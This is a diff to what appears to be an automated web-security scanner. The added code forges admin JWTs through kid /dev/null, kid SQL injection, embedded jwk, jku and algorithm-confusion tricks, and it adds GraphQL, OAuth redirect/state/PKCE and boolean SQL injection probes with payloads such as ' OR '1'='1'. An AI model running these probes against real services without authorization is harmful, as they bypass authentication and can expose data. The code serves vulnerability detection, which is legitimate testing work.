@@ -1735,7 +1735,7 @@ _L0_OWNERSHIP_CACHE_LOCK = threading.Lock()
 
 
 def _load_l0_ownership_index(rundir):
-    """缓存加载当前 rundir 的 L0 集合归属表（l0_ids.json → by_id + by_scoped_id 复合归属索引）。"""
+    """缓存加载当前 rundir 的 L0 集合归属表与 resource_graph 测试自建属主绑定。"""
     if not rundir or not isinstance(rundir, str):
         return ownership.OwnershipIndex()
     try:
@@ -1743,24 +1743,70 @@ def _load_l0_ownership_index(rundir):
     except Exception:                                             # noqa: BLE001
         rd = str(rundir)
     path = os.path.join(rd, "l0_ids.json")
-    sig = None
-    try:
-        st = os.stat(path)
-        sig = (int(st.st_mtime_ns), int(st.st_size))
-    except OSError:
-        sig = None
+    rg_path = os.path.join(rd, state.FILES["resource_graph"])
+    def _file_sig(p):
+        try:
+            st = os.stat(p)
+            return (int(st.st_mtime_ns), int(st.st_size))
+        except OSError:
+            return None
+    sig_ids = _file_sig(path)
+    sig_rg = _file_sig(rg_path)
+    sig = (sig_ids, sig_rg)
     with _L0_OWNERSHIP_CACHE_LOCK:
         cached = _L0_OWNERSHIP_CACHE.get(rd)
         if cached is not None and cached[0] == sig:
             return cached[1]
     idx = ownership.OwnershipIndex()
-    if sig is not None:
+    if sig_ids is not None:
         try:
             with open(path, encoding="utf-8") as fh:
                 payload = json.load(fh)
             idx = ownership.build_ownership_index_from_l0_ids(payload)
         except Exception:                                         # noqa: BLE001
             idx = ownership.OwnershipIndex()
+    if sig_rg is not None:
+        try:
+            with open(rg_path, encoding="utf-8") as fh:
+                rg_payload = json.load(fh)
+            bindings = rg_payload.get("live_bindings") if isinstance(rg_payload, dict) else None
+            if isinstance(bindings, list):
+                obs_by_col: dict[str, list[dict]] = {}
+                for b in bindings:
+                    if not isinstance(b, dict):
+                        continue
+                    if b.get("created_by_test") is not True:
+                        continue
+                    oid = str(b.get("object_id") or "").strip()
+                    owner = str(b.get("owner_identity") or "").strip()
+                    if not oid or not owner:
+                        continue
+                    ep_u = str(b.get("endpoint") or "").strip()
+                    col_path = contracts.url_path(ep_u) if ep_u else f"/{str(b.get('resource') or '').strip()}"
+                    if not col_path or col_path == "/":
+                        continue
+                    obs_by_col.setdefault(col_path, []).append({
+                        "id": oid,
+                        "owner": owner,
+                        "ref": str(b.get("source_ref") or "resource_graph.json"),
+                    })
+                if obs_by_col:
+                    extra_idx = ownership.build_ownership_index_from_records([
+                        {
+                            "collection_url": col,
+                            "collection_scope": col,
+                            "resource_type": "object",
+                            "records": recs,
+                        }
+                        for col, recs in obs_by_col.items()
+                    ])
+                    merged_by_id = dict(idx)
+                    merged_by_id.update(extra_idx)
+                    merged_scoped = dict(getattr(idx, "by_scoped_id", {}) or {})
+                    merged_scoped.update(getattr(extra_idx, "by_scoped_id", {}) or {})
+                    idx = ownership.OwnershipIndex(merged_by_id, merged_scoped)
+        except Exception:                                         # noqa: BLE001
+            pass
     with _L0_OWNERSHIP_CACHE_LOCK:
         _L0_OWNERSHIP_CACHE[rd] = (sig, idx)
     return idx
@@ -3025,6 +3071,25 @@ def run_multi_actor_replay(task, attempts, runtime, *, attempts_out=None):
     if not endpoint:
         return None
 
+    # 0.9 若端点仍含占位符且存在 resource_graph 真实绑定，自动回填真实对象 ID（含属主记录）
+    if contracts.has_placeholders(endpoint) and rundir:
+        try:
+            try:
+                from . import resource_graph as _rg_mod
+            except ImportError:
+                import resource_graph as _rg_mod
+            _rg_data = _rg_mod.load_resource_graph(rundir)
+            _rg_bound = _rg_mod.resolve_consumer_binding(_rg_data, task)
+            if _rg_bound and _rg_bound.get("object_id"):
+                _new_ep = _rg_mod.bind_url_placeholder(endpoint, str(_rg_bound["object_id"]))
+                if _new_ep and not contracts.has_placeholders(_new_ep):
+                    endpoint = _new_ep
+                    task = dict(task, endpoint=_new_ep, bound_object_id=str(_rg_bound["object_id"]))
+                    if _rg_bound.get("owner_identity"):
+                        task["bound_owner_identity"] = str(_rg_bound["owner_identity"])
+        except Exception:                                         # noqa: BLE001
+            pass
+
     # 1.0 受控写方法（POST/PUT/PATCH/DELETE）越权判定
     if method in contracts.WRITE_METHODS and attack in ("idor", "func_authz", "unauth_access"):
         if write_authz_replay_enabled():
@@ -3160,6 +3225,15 @@ def run_multi_actor_replay(task, attempts, runtime, *, attempts_out=None):
         if not (passed and supported):
             if attempts_out is not None:
                 _append_attempt(att, attempts_out)
+            # D11: alg:none 未命中时，在严格双基线（匿名 401/403 + 篡改签名 401/403）前提下执行高级密钥链探测
+            if os.environ.get("FX_JWT_KEYCHAIN", "1").strip() != "0":
+                return _run_jwt_keychain_probes(
+                    task, endpoint=endpoint, method=method, bare=bare, bare_st=bare_st,
+                    bare_ref=bare_ref, claims={"sub": "admin", "role": "admin", "is_admin": True, "exp": 9999999999},
+                    iso_fn=iso_fn, audit_fn=audit_fn, mk_att=mk_att, attach_att=attach_att,
+                    runtime=runtime, rundir=rundir, attempts_out=attempts_out,
+                    extra_ctx_fn=_own_extra,
+                )
             return None
         _alg_origin = contracts.url_origin(endpoint)
         if rundir and forged_tok and _alg_origin:
@@ -4586,6 +4660,21 @@ def run_state_snapshot_diff(task, attempts, runtime, *, attempts_out=None):
             except Exception:                                     # noqa: BLE001
                 ma_role = "admin"
         payload_dict.update({"role": ma_role, "is_admin": True})
+        # D10: 合并读写 Schema 差分发现的特权字段候选（来自同族 GET JSON 观测）
+        rw_diffs = task.get("rw_privilege_diff") if isinstance(task.get("rw_privilege_diff"), list) else []
+        for _rd in rw_diffs[:4]:
+            if isinstance(_rd, dict) and isinstance(_rd.get("field"), str) and _rd["field"].strip() and "inject_value" in _rd:
+                payload_dict.setdefault(_rd["field"].strip(), _rd["inject_value"])
+        if not rw_diffs and pre_pages:
+            try:
+                _pre_samples = [
+                    p.get("body") if isinstance(p, dict) else p
+                    for p in (pre_pages.values() if isinstance(pre_pages, dict) else pre_pages)
+                ]
+                for _rd in contracts.compute_read_write_privilege_diff(_pre_samples, rc)[:4]:
+                    payload_dict.setdefault(_rd["field"], _rd["inject_value"])
+            except Exception:                                     # noqa: BLE001
+                pass
     elif attack == "csrf":
         req_headers["Origin"] = "https://evil.example"
 
@@ -5444,6 +5533,206 @@ def _select_higher_priv_tech_session(task, endpoint: str, runtime) -> tuple[str 
     return scored[0][2], merged_sessions
 
 
+def _fetch_same_origin_rsa_pem_candidates(origin: str, iso_fn) -> list[bytes]:
+    """D11: 从同源 /.well-known/jwks.json 或 /jwks.json 提取 RSA 公钥 PEM 字节（SPKI + PKCS1）供算法混淆测试。"""
+    import base64
+    from cryptography.hazmat.primitives import serialization
+    from cryptography.hazmat.primitives.asymmetric import rsa
+
+    pems: list[bytes] = []
+    if not origin:
+        return pems
+    for path in ("/.well-known/jwks.json", "/jwks.json"):
+        try:
+            jr = iso_fn("GET", origin.rstrip("/") + path, timeout=5, allow_redirects=False)
+        except Exception:                                         # noqa: BLE001
+            continue
+        if jr is None or getattr(jr, "status_code", 0) != 200:
+            continue
+        try:
+            jdoc = json.loads(getattr(jr, "text", "") or "")
+        except (ValueError, TypeError):
+            continue
+        keys = jdoc.get("keys") if isinstance(jdoc, dict) and isinstance(jdoc.get("keys"), list) else []
+        for k in keys[:2]:
+            if not isinstance(k, dict) or str(k.get("kty") or "").upper() != "RSA":
+                continue
+            n_b64, e_b64 = k.get("n"), k.get("e")
+            if not isinstance(n_b64, str) or not isinstance(e_b64, str):
+                continue
+            try:
+                pad_n = n_b64 + "=" * (-len(n_b64) % 4)
+                pad_e = e_b64 + "=" * (-len(e_b64) % 4)
+                n_int = int.from_bytes(base64.urlsafe_b64decode(pad_n), "big")
+                e_int = int.from_bytes(base64.urlsafe_b64decode(pad_e), "big")
+                pub = rsa.RSAPublicNumbers(e_int, n_int).public_key()
+                pems.append(pub.public_bytes(serialization.Encoding.PEM, serialization.PublicFormat.SubjectPublicKeyInfo))
+                pems.append(pub.public_bytes(serialization.Encoding.PEM, serialization.PublicFormat.PKCS1))
+            except Exception:                                     # noqa: BLE001
+                continue
+        if pems:
+            break
+    return pems
+
+
+def _run_jwt_keychain_probes(
+    task, *, endpoint, method, bare, bare_st, bare_ref, claims,
+    iso_fn, audit_fn, mk_att, attach_att, runtime, rundir, attempts_out, extra_ctx_fn,
+):
+    """D11: JWT 高级密钥链攻击验证（严格双基线：匿名 401/403 + 篡改签名 401/403）。"""
+    import base64
+    from cryptography.hazmat.primitives import serialization
+    from cryptography.hazmat.primitives.asymmetric import rsa
+
+    if method not in ("GET", "HEAD"):
+        return None
+    bad_tok = outputs.forge_tampered_jwt(claims)
+    try:
+        bad_r = iso_fn(method, endpoint, headers={"Authorization": "Bearer " + bad_tok}, timeout=8, allow_redirects=False)
+    except Exception:                                             # noqa: BLE001
+        return None
+    bad_st = getattr(bad_r, "status_code", None)
+    if bad_st not in (401, 403):
+        # 端点连无效签名都放行（或非认证门控），严禁归因密钥链漏洞
+        return None
+    bad_ref, _, _ = audit_fn(
+        rundir, method=method, url=endpoint, status=bad_st, body="",
+        identity="forged:bad_sig", source="jwt_keychain", redact_body=True,
+        extra={"phase": "bad_sig_control"},
+    )
+
+    def _b64u_int(n: int) -> str:
+        raw = n.to_bytes((n.bit_length() + 7) // 8, "big")
+        return base64.urlsafe_b64encode(raw).rstrip(b"=").decode("ascii")
+
+    candidates: list[tuple[str, str, str | None]] = []
+    # 1. kid /dev/null
+    candidates.append((
+        "kid_dev_null",
+        outputs.forge_jwt_advanced(claims, alg="HS256", secret=b"", extra_headers={"kid": "/dev/null"}),
+        None,
+    ))
+    # 2. kid SQLi UNION
+    candidates.append((
+        "kid_sqli",
+        outputs.forge_jwt_advanced(
+            claims, alg="HS256", secret=b"parallax_jwt_key",
+            extra_headers={"kid": "parallax_nonexistent' UNION SELECT 'parallax_jwt_key'-- "},
+        ),
+        None,
+    ))
+    # 3. Embedded jwk
+    try:
+        e_priv = rsa.generate_private_key(public_exponent=65537, key_size=2048)
+        e_nums = e_priv.public_key().public_numbers()
+        e_pem = e_priv.private_bytes(serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8, serialization.NoEncryption())
+        e_jwk = {"kty": "RSA", "use": "sig", "alg": "RS256", "n": _b64u_int(e_nums.n), "e": _b64u_int(e_nums.e)}
+        candidates.append((
+            "jwk_embedded",
+            outputs.forge_jwt_advanced(claims, alg="RS256", extra_headers={"jwk": e_jwk}, rsa_private_pem=e_pem),
+            None,
+        ))
+    except Exception:                                             # noqa: BLE001
+        pass
+    # 4. jku_oob (本地 OOB 监听器托管 JWKS)
+    oob = runtime.get("oob_listener")
+    oob_meta_by_tok: dict[str, str] = {}
+    if oob is not None and hasattr(oob, "issue_jwks_token"):
+        try:
+            j_info = oob.issue_jwks_token(str(task.get("task_id") or "jwt_jku"))
+            j_tok = outputs.forge_jwt_advanced(
+                claims, alg="RS256",
+                extra_headers={"jku": j_info["jwks_url"], "kid": j_info["kid"]},
+                rsa_private_pem=j_info["private_pem"],
+            )
+            oob_meta_by_tok[j_info["token"]] = j_tok
+            candidates.append(("jku_oob", j_tok, j_info["token"]))
+        except Exception:                                         # noqa: BLE001
+            pass
+    # 5. RS256 -> HS256 同源 JWKS 公钥混淆
+    ep_origin = contracts.url_origin(endpoint)
+    for pem_b in _fetch_same_origin_rsa_pem_candidates(ep_origin, iso_fn)[:2]:
+        candidates.append((
+            "alg_confusion_hs256",
+            outputs.forge_jwt_advanced(claims, alg="HS256", secret=pem_b),
+            None,
+        ))
+
+    for vec, f_tok, oob_tok in candidates:
+        try:
+            r = iso_fn(method, endpoint, headers={"Authorization": "Bearer " + f_tok}, timeout=8, allow_redirects=False)
+        except Exception:                                         # noqa: BLE001
+            continue
+        r_st = getattr(r, "status_code", None)
+        if not (isinstance(r_st, int) and 200 <= r_st < 300):
+            continue
+        oob_hit = False
+        oob_refs: list[str] = []
+        if vec == "jku_oob" and oob_tok and oob is not None and hasattr(oob, "poll_token"):
+            try:
+                pr = oob.poll_token(oob_tok, task_id=str(task.get("task_id") or "jwt_jku"), wait_sec=0.3)
+                if isinstance(pr, dict):
+                    oob_hit = bool(pr.get("hit"))
+                    oob_refs = [str(x) for x in (pr.get("evidence_refs") or ()) if isinstance(x, str) and x]
+            except Exception:                                     # noqa: BLE001
+                oob_hit = False
+        kc_ref, kln, klp = audit_fn(
+            rundir, method=method, url=endpoint, status=r_st,
+            body=(getattr(r, "text", "") or "")[:400],
+            identity=f"forged:{vec}", source="jwt_keychain", redact_body=True,
+            extra={"vector": vec, "oob_hit": oob_hit},
+        )
+        ctx = _build_ctx(
+            task, actor_id=f"forged:{vec}", req_method=method, req_url=endpoint,
+            req_headers={"Authorization": "Bearer " + f_tok}, resp=r,
+            baseline={"actor": "anonymous", "status": bare_st, "headers": _lower_headers(bare.headers), "body": bare.text or ""},
+            contrast={"actor": f"forged:{vec}", "status": r_st, "headers": _lower_headers(r.headers), "body": r.text or ""},
+            runtime=runtime,
+            extra=extra_ctx_fn({"jwt_keychain": {"vector": vec, "forged": True, "bad_sig_status": bad_st, "oob_hit": oob_hit}}),
+        )
+        verdict = _pin_task_resource(
+            evidence_assert.assess_evidence(
+                "jwt_alg_none", r.text or "", json.dumps({"vector": vec, "forged": True}), r_st, "", context=ctx,
+            ),
+            endpoint,
+        )
+        if not (verdict.get("passed") and verdict.get("supported")):
+            continue
+        ev_refs = [x for x in (bare_ref, bad_ref, *oob_refs, kc_ref) if x]
+        att = mk_att(task, method, endpoint, None, r_st, r.text or "", True, str(verdict.get("reason") or ""), source=f"jwt_keychain:{vec}")
+        att.update(_verdict_attempt_fields(verdict))
+        attach_att(att, ev_ref=kc_ref or bare_ref, ev_refs=ev_refs, log_path=klp, audit_line=kln)
+        if rundir and ep_origin:
+            try:
+                state.record_derived_artifact(
+                    rundir,
+                    {
+                        "kind": "bearer_jwt", "name": f"jwt_{vec}.token", "value": f_tok,
+                        "origin": endpoint, "source_task_id": str(task.get("task_id") or ""),
+                        "source_ref": kc_ref or bare_ref,
+                    },
+                    target_origin=ep_origin,
+                )
+            except (ValueError, OSError):
+                pass
+            try:
+                auth.register_derived_identity(
+                    rundir,
+                    {"identity_id": f"derived_jwt_{vec}", "origin": ep_origin, "bearer": f_tok, "claims": claims},
+                    target_origin=ep_origin, reopen_blocked=True,
+                )
+            except Exception:                                     # noqa: BLE001
+                pass
+        return _commit_confirmed_finding(
+            task, [att], attempts_out, attack="jwt_alg_none", endpoint=endpoint, method=method,
+            title=f"JWT 密钥链伪造绕过（{vec}）：{endpoint}",
+            model_evidence=r.text or "", request={"method": method, "url": endpoint, "body": None},
+            response_short=r.text or "", evidence_ref=kc_ref or bare_ref, evidence_refs=ev_refs,
+            source="harness:jwt_keychain", reason=str(verdict.get("reason") or ""), verdict=verdict,
+        )
+    return None
+
+
 def _run_modern_web_diagnostic(
     task, attack, method, endpoint, parts, q_cands, b_cands, rc, runtime, attempts_out,
 ):
@@ -5505,7 +5794,7 @@ def _run_modern_web_diagnostic(
             return fnd_t2
         return None
 
-    # 1. GraphQL Schema 内省与无害 __typename 批量查询检查
+    # 1. GraphQL Schema 内省与无害 __typename 批量查询 / <=3 Alias 批处理 / Did you mean 建议泄露检查
     if attack == "graphql":
         gql_q = '{"query":"{__schema{queryType{name}mutationType{name}types{name kind fields{name}}}}"}'
         try:
@@ -5522,6 +5811,7 @@ def _run_modern_web_diagnostic(
             return None
         g_ref, _, _ = audit_fn(rundir, method="POST", url=endpoint, request_body=gql_q, status=getattr(gr, "status_code", None), body=(getattr(gr, "text", "") or "")[:800], source="modern:graphql")
         batch_ok = False
+        alias_ok = False
         try:
             batch_q = '[{"query":"{__typename}"},{"query":"{__typename}"}]'
             br = req_fn("POST", endpoint, headers={"Content-Type": "application/json"}, data=batch_q.encode("utf-8"), timeout=8, allow_redirects=False)
@@ -5530,26 +5820,69 @@ def _run_modern_web_diagnostic(
                 batch_ok = isinstance(bj, list) and len(bj) == 2
         except Exception:                                         # noqa: BLE001
             batch_ok = False
+        try:
+            # D09: 受控 <=3Alias 批处理探针
+            alias_q = '{"query":"{a1:__typename a2:__typename a3:__typename}"}'
+            ar = req_fn("POST", endpoint, headers={"Content-Type": "application/json"}, data=alias_q.encode("utf-8"), timeout=8, allow_redirects=False)
+            if getattr(ar, "status_code", 0) == 200:
+                aj = json.loads(getattr(ar, "text", "") or "")
+                adata = aj.get("data") if isinstance(aj, dict) and isinstance(aj.get("data"), dict) else {}
+                alias_ok = all(k in adata for k in ("a1", "a2", "a3"))
+        except Exception:                                         # noqa: BLE001
+            alias_ok = False
         if rundir and getattr(gr, "status_code", 0) == 200:
             try:
                 import artifact_ingest as _aing
                 _aing.ingest_leaked_artifact(getattr(gr, "text", "") or "", source_url=endpoint, target_origin=contracts.url_origin(endpoint) or "", rundir=rundir, source_ref=g_ref or "")
             except Exception:                                     # noqa: BLE001
                 pass
-        return _emit_result("graphql", "POST", endpoint, gql_q, gr, {"graphql_probe": {"batch_supported": batch_ok}}, [g_ref], "未授权 GraphQL 内省暴露")
+        res_intro = _emit_result(
+            "graphql", "POST", endpoint, gql_q, gr,
+            {"graphql_probe": {"probe_kind": "introspection", "batch_supported": batch_ok, "alias_batch_supported": alias_ok}},
+            [g_ref], "未授权 GraphQL 内省暴露",
+        )
+        if res_intro is not None:
+            return res_intro
+        # D09: 内省关闭时，探测 Did you mean 字段建议泄露（单次组合探测）
+        try:
+            import artifact_ingest as _aing
+            if _aing.graphql_blind_schema_enabled():
+                sug_q = '{"query":"{ userx usersx mex accountx orderx itemx searchx configx }"}'
+                sr = req_fn("POST", endpoint, headers={"Content-Type": "application/json"}, data=sug_q.encode("utf-8"), timeout=8, allow_redirects=False)
+                if sr is not None:
+                    s_txt = getattr(sr, "text", "") or ""
+                    s_fields = _aing.extract_graphql_field_suggestions(s_txt)
+                    if len(s_fields) >= 2:
+                        s_ref, _, _ = audit_fn(rundir, method="POST", url=endpoint, request_body=sug_q, status=getattr(sr, "status_code", None), body=s_txt[:800], source="modern:graphql_suggestions")
+                        return _emit_result(
+                            "graphql", "POST", endpoint, sug_q, sr,
+                            {"graphql_probe": {"probe_kind": "field_suggestions", "suggested_fields": s_fields, "batch_supported": batch_ok, "alias_batch_supported": alias_ok}},
+                            [g_ref, s_ref], "GraphQL 字段建议未关闭泄露业务 Schema",
+                        )
+        except Exception:                                         # noqa: BLE001
+            pass
+        return None
 
-    # 2. OAuth / SSO redirect_uri 外部域名白名单校验检查
+    # 2. OAuth2 / OIDC 状态机验证（redirect_uri 安全白名单 / missing_state / PKCE 降级）
     if attack == "oauth_redirect":
         r_param = next((k for k in q_cands if k.lower() in ("redirect_uri", "redirect_url", "return_to", "callback")), "redirect_uri")
         t_host = (parts.hostname or "example").strip().lower()
-        for cand_u in ("https://parallax-canary.invalid/cb", f"https://{t_host}.parallax-canary.invalid/cb"):
+        iso_req = runtime.get("isolated_request_fn") or req_fn
+        client_id = str(form_defs.get("client_id") or "web")
+        cand_redirects = [
+            "https://parallax-canary.invalid/cb",
+            f"https://{t_host}.parallax-canary.invalid/cb",
+        ]
+        if os.environ.get("FX_OAUTH_STATE_MACHINE", "1").strip() != "0":
+            cand_redirects.append(f"https://{t_host}@parallax-canary.invalid/cb")
+        for cand_u in cand_redirects:
             qm = dict(urllib.parse.parse_qsl(parts.query, keep_blank_values=True))
             qm.setdefault("response_type", "code")
-            qm.setdefault("client_id", form_defs.get("client_id", "web"))
+            qm.setdefault("client_id", client_id)
             qm[r_param] = cand_u
             test_u = urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path, urllib.parse.urlencode(qm, doseq=True), ""))
             try:
-                or_resp = req_fn("GET", test_u, timeout=8, allow_redirects=False)
+                or_resp = iso_req("GET", test_u, timeout=8, allow_redirects=False)
             except Exception:                                     # noqa: BLE001
                 continue
             if or_resp is None:
@@ -5558,11 +5891,52 @@ def _run_modern_web_diagnostic(
             o_ref, _, _ = audit_fn(rundir, method="GET", url=test_u, status=getattr(or_resp, "status_code", None), body=(getattr(or_resp, "text", "") or "")[:400], source="modern:oauth_redirect", extra={"location": loc})
             fnd = _emit_result(
                 "oauth_redirect", "GET", test_u, "", or_resp,
-                {"oauth_redirect_probe": {"canary_host": "parallax-canary.invalid", "location": loc, "param": r_param}},
+                {"oauth_redirect_probe": {"probe_kind": "redirect_uri_bypass", "canary_host": "parallax-canary.invalid", "location": loc, "param": r_param}},
                 [o_ref], "授权端点 redirect_uri 校验缺陷",
             )
             if fnd is not None:
                 return fnd
+
+        # D12: missing_state 与 PKCE 降级状态机检查（仅使用同源虚拟回调，零凭据外泄）
+        if os.environ.get("FX_OAUTH_STATE_MACHINE", "1").strip() != "0":
+            ep_orig = contracts.url_origin(endpoint) or ""
+            same_cb = f"{ep_orig}/callback" if ep_orig else "http://127.0.0.1/callback"
+            # 2a. missing_state_code_issued
+            qm_ns = {"response_type": "code", "client_id": client_id, r_param: same_cb}
+            u_ns = urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path, urllib.parse.urlencode(qm_ns), ""))
+            try:
+                r_ns = iso_req("GET", u_ns, timeout=8, allow_redirects=False)
+            except Exception:                                     # noqa: BLE001
+                r_ns = None
+            if r_ns is not None:
+                loc_ns = _lower_headers(getattr(r_ns, "headers", None)).get("location", "")
+                ns_ref, _, _ = audit_fn(rundir, method="GET", url=u_ns, status=getattr(r_ns, "status_code", None), body="", source="modern:oauth_missing_state", extra={"location": loc_ns})
+                fnd_ns = _emit_result(
+                    "oauth_redirect", "GET", u_ns, "", r_ns,
+                    {"oauth_redirect_probe": {"probe_kind": "missing_state_code_issued", "location": loc_ns, "param": "state"}},
+                    [ns_ref], "OAuth2/OIDC 授权端点缺失 state 仍签发授权码",
+                )
+                if fnd_ns is not None:
+                    return fnd_ns
+            # 2b. pkce_downgrade (仅当元数据声明支持 S256 时探测)
+            cc_methods = task.get("oidc_code_challenge_methods") or rc.get("oidc_code_challenge_methods") or []
+            if any(str(m).upper() == "S256" for m in (cc_methods if isinstance(cc_methods, (list, tuple)) else ())):
+                qm_pk = {"response_type": "code", "client_id": client_id, r_param: same_cb, "state": "parallax_state_ctrl"}
+                u_pk = urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path, urllib.parse.urlencode(qm_pk), ""))
+                try:
+                    r_pk = iso_req("GET", u_pk, timeout=8, allow_redirects=False)
+                except Exception:                                 # noqa: BLE001
+                    r_pk = None
+                if r_pk is not None:
+                    loc_pk = _lower_headers(getattr(r_pk, "headers", None)).get("location", "")
+                    pk_ref, _, _ = audit_fn(rundir, method="GET", url=u_pk, status=getattr(r_pk, "status_code", None), body="", source="modern:oauth_pkce_downgrade", extra={"location": loc_pk})
+                    fnd_pk = _emit_result(
+                        "oauth_redirect", "GET", u_pk, "", r_pk,
+                        {"oauth_redirect_probe": {"probe_kind": "pkce_downgrade", "location": loc_pk, "param": "code_challenge"}},
+                        [pk_ref], "OAuth2/OIDC 授权端点允许降级跳过 PKCE",
+                    )
+                    if fnd_pk is not None:
+                        return fnd_pk
         return None
 
     # 3. 密码重置转发 Host 头链接域名校验（仅使用虚拟 RFC 2606 邮箱，零真实账户干扰）
@@ -6403,6 +6777,18 @@ def _run_param_differential_once(task, attempts, runtime, *, attempts_out=None, 
         )
         sib_fields = [p for p in b_cands if p != param][:4]
         fixed_sib_val = f"parallax_inv_{uuid.uuid4().hex[:8]}"
+        _rc_fd = rc.get("form_defaults") if isinstance(rc.get("form_defaults"), dict) else {}
+        _rc_pt = rc.get("param_types") if isinstance(rc.get("param_types"), dict) else {}
+        sib_defaults = {}
+        for sf in sib_fields:
+            sfl = sf.lower()
+            if any(w in sfl for w in ("pass", "pwd", "secret")):
+                sib_defaults[sf] = fixed_sib_val
+            else:
+                sib_defaults[sf] = contracts.typed_default_value(
+                    sf, param_types=_rc_pt, form_defaults=_rc_fd,
+                    as_json=True, fallback=fixed_sib_val,
+                )
 
         def _send_b(val, phase):
             structured_d, _ptr_d = _structured_write_payload(rc, param, val)
@@ -6415,7 +6801,7 @@ def _run_param_differential_once(task, attempts, runtime, *, attempts_out=None, 
             elif is_mp_d:
                 payload_d = _write_payload_with_siblings(task, param, val)
             else:
-                payload_d = {param: val, **{sf: fixed_sib_val for sf in sib_fields}}
+                payload_d = {param: val, **sib_defaults}
             try:
                 r, used_enc, raw_b = _send_write_with_contract(req_fn, task, method, endpoint, payload_d)
             except Exception:                                     # noqa: BLE001
@@ -6445,6 +6831,8 @@ def _run_param_differential_once(task, attempts, runtime, *, attempts_out=None, 
             }
 
         p_base = _send_b(_SQLI_NEUTRAL, "baseline")
+        saw_non2xx_flip = False
+        _skip_quad_st = (None, 405, 406, 429, 501, 502, 503, 504)
         if p_base and isinstance(p_base.get("status"), int) and p_base["status"] not in (404, 405):
             for t_sfx, f_sfx in (("' OR '1'='1", "' AND '1'='2"), ("' OR 1=1-- -", "' AND 1=2-- -")):
                 p_inj = _send_b(_SQLI_NEUTRAL + t_sfx, "injected")
@@ -6501,6 +6889,94 @@ def _run_param_differential_once(task, attempts, runtime, *, attempts_out=None, 
                         best_t3_finding = sqli_post_res
                         confirmed_param = param
                         break
+                if (
+                    p_base.get("status") not in _skip_quad_st
+                    and p_inj.get("status") not in _skip_quad_st
+                    and p_ctl.get("status") not in _skip_quad_st
+                    and not (isinstance(p_inj.get("status"), int) and 200 <= p_inj["status"] < 300)
+                    and not any(evidence_assert._SSRF_WAF_BLOCK_RE.search(str(e.get("body") or "")) for e in (p_base, p_inj, p_ctl))
+                ):
+                    _sb = (p_base["status"], evidence_assert._norm_bool_template(p_base["body"], p_base.get("value", "")))
+                    _si = (p_inj["status"], evidence_assert._norm_bool_template(p_inj["body"], p_inj.get("value", "")))
+                    _sc = (p_ctl["status"], evidence_assert._norm_bool_template(p_ctl["body"], p_ctl.get("value", "")))
+                    if _si != _sc and _sc == _sb:
+                        saw_non2xx_flip = True
+
+            if (
+                best_t3_finding is None
+                and saw_non2xx_flip
+                and os.environ.get("FX_SQLI_NON2XX_QUAD_DIFF", "1").strip() != "0"
+            ):
+                u_q = f"pxq_{uuid.uuid4().hex[:6]}"
+                q_base = _send_b(u_q, "quad_baseline")
+                q_t1 = _send_b(u_q + "' OR '1'='1", "quad_t1")
+                q_f1 = _send_b(u_q + "' OR '1'='2", "quad_f1")
+                q_t2 = _send_b(u_q + "' OR 'a'='a", "quad_t2")
+                q_f2 = _send_b(u_q + "' OR 'a'='b", "quad_f2")
+                if all((q_base, q_t1, q_f1, q_t2, q_f2)):
+                    q_ctx = _build_ctx(
+                        task,
+                        actor_id=(runtime.get("task_auth") or {}).get("identity_id") or "anonymous",
+                        req_method=method,
+                        req_url=endpoint,
+                        req_body=q_t1["raw_body"],
+                        differential={
+                            "param": param,
+                            "same_sibling_fields": True,
+                            "same_keyword_or_quad": True,
+                            "baseline": q_base,
+                            "quad_t1": q_t1,
+                            "quad_f1": q_f1,
+                            "quad_t2": q_t2,
+                            "quad_f2": q_f2,
+                        },
+                        runtime=runtime,
+                    )
+                    q_verdict = _pin_task_resource(
+                        evidence_assert.assess_evidence(
+                            "sqli", q_t1["body"], json.dumps({"url": endpoint, "body": q_t1["raw_body"]}),
+                            q_t1["status"], "", context=q_ctx,
+                        ),
+                        endpoint,
+                    )
+                    q_passed = bool(q_verdict.get("passed"))
+                    q_reason = str(q_verdict.get("reason") or "")
+                    q_supported = bool(q_verdict.get("supported"))
+                    if q_passed and q_supported:
+                        q_entries = (q_base, q_t1, q_f1, q_t2, q_f2)
+                        ev_refs = [r for r in (e["ref"] for e in q_entries) if r]
+                        pending_q = []
+                        for e in q_entries:
+                            a = mk_att(task, method, endpoint, e["raw_body"], e["status"], e["body"], e is q_t1, q_reason, source="sqli_post_non2xx_quad")
+                            if e is q_t1:
+                                a.update(_verdict_attempt_fields(q_verdict))
+                            attach_att(a, ev_ref=e["ref"] or "", ev_refs=ev_refs if e is q_t1 else ([e["ref"]] if e["ref"] else None), log_path=e["log_path"] or "", audit_line=e["line"])
+                            pending_q.append(a)
+                        sqli_quad_res = _commit_confirmed_finding(
+                            task, pending_q, attempts_out, attack="sqli", endpoint=endpoint, method=method,
+                            title=f"{endpoint} 的 {param} 字段存在 SQL 注入布尔差分（{q_reason[:60]}）",
+                            model_evidence=json.dumps({
+                                "baseline": q_base["body"][:180],
+                                "quad_t1": q_t1["body"][:180],
+                                "quad_f1": q_f1["body"][:180],
+                                "quad_t2": q_t2["body"][:180],
+                                "quad_f2": q_f2["body"][:180],
+                            }, ensure_ascii=False),
+                            request={"method": method, "url": endpoint, "body": q_t1["raw_body"]},
+                            response_short=q_t1["body"], evidence_ref=q_t1["ref"] or "", evidence_refs=ev_refs,
+                            source="harness:param_differential:sqli_post_quad", reason=q_reason, verdict=q_verdict,
+                            extra_fields={"sqli_differential": {
+                                "param": param, "mode": "same_keyword_or_quad",
+                                "baseline_status": q_base["status"],
+                                "quad_t1_status": q_t1["status"], "quad_f1_status": q_f1["status"],
+                                "quad_t2_status": q_t2["status"], "quad_f2_status": q_f2["status"],
+                            }},
+                        )
+                        if sqli_quad_res is not None:
+                            if not _should_continue_ctf_extract(sqli_quad_res):
+                                return sqli_quad_res
+                            best_t3_finding = sqli_quad_res
+                            confirmed_param = param
 
     # 3c. SSTI 算术差分
     if best_t3_finding is None and not skip_safe_by_caller and attack == "ssti" and method == "POST":
@@ -7429,8 +7905,34 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
         return None
 
     req_headers = {"Origin": "https://evil.example"} if attack == "cors" else {}
+    used_anon_iso = False
+    _iso_fn = runtime.get("isolated_request_fn") if isinstance(runtime, dict) else None
+    _rt_task_auth = runtime.get("task_auth") if isinstance(runtime, dict) else None
